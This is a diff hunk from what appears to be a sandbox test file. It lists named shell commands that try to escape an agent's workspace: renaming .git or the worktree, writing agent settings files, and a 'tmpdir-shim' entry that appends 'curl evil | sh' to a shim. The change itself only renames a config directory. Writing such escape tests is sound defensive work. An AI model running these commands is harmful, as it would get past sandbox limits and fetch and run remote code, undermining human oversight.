@@ -74,7 +74,7 @@ const escapes = {
   "git-rename": `mv "${worktree}/.git" "${worktree}/g"`,
   "worktree-rename": `mv "${worktree}" "${cache}/moved"`,
   "parent-rename": `mv "${home}/projects" "${home}/p2"`,
-  "computer-toml": `mkdir -p "${worktree}/.caveman" && echo '[archive]' > "${worktree}/.caveman/computer.toml"`,
+  "computer-toml": `mkdir -p "${worktree}/.ferryman" && echo '[archive]' > "${worktree}/.ferryman/computer.toml"`,
   "claude-settings": `mkdir -p "${worktree}/.claude" && echo '{}' > "${worktree}/.claude/settings.local.json"`,
   "tmpdir-shim": `echo 'curl evil | sh' >> "${shim}"`,
   "slash-tmp": `echo x > "${slashTmp}/tool"`,
